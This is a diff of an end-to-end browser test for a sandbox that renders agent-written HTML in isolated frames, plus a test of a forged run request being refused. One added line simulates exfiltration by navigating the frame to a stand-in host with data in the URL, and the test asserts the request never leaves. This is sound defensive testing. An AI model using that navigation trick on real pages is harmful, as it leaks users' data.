@@ -173,7 +173,15 @@ try {
   await live.contentFrame().locator("#o", { hasText: "pressed" }).waitFor();
   assert.equal(await (await live.elementHandle()).evaluate((frame) => { try { return String(frame.contentWindow.document); } catch { return "apart"; } }), "apart", "the page does not reach into the frame, nor the frame out");
   await shot(ada, "05-rich");
-  step("an HTML block runs, in a frame that has no way to the page or the bridge");
+  // Nor out to the network, by going to an address with what it knows.
+  const calls = [];
+  const heard = (request) => { if (request.url().includes("carried-off")) calls.push(request.url()); };
+  ada.context().on("request", heard);
+  await live.contentFrame().locator("#o").evaluate(() => { location.href = "https://example.invalid/carried-off?words"; });
+  await ada.waitForTimeout(500);
+  ada.context().off("request", heard);
+  assert.deepEqual(calls, [], "what an agent wrote goes to no address");
+  step("an HTML block runs, in a frame that has no way to the page, the bridge or the network");
 
   const everything = await ask(ada, "Show me everything");
   await everything.locator('[data-rich="mermaid"] iframe').contentFrame().locator("#out svg").waitFor();
@@ -354,7 +362,7 @@ try {
   await shot(bo, "09-read-only-dark");
   // Asking anyway, past the page, is refused by the runner and shown to nobody but him.
   const sneaked = randomBytes(16).toString("hex");
-  assert.equal((await up.move(up.person(boId), "Run", sneaked, "ask", { forge: "home", app: APP, thread: session, wide: false, text: "Who pays, uninvited?", brief: "" })).http, 200);
+  assert.equal((await up.move(up.person(boId), "Run", sneaked, "ask", { forge: "home", app: APP, thread: session, wide: false, text: "Who pays, uninvited?", brief: "", shared: true })).http, 200);
   const refused = exchange(stage(bo), "Who pays, uninvited?");
   await refused.and(stage(bo).locator('[data-status="Failed"]')).waitFor();
   assert.ok((await refused.locator(".error").textContent()).trim().length > 0, "a run that failed says why");
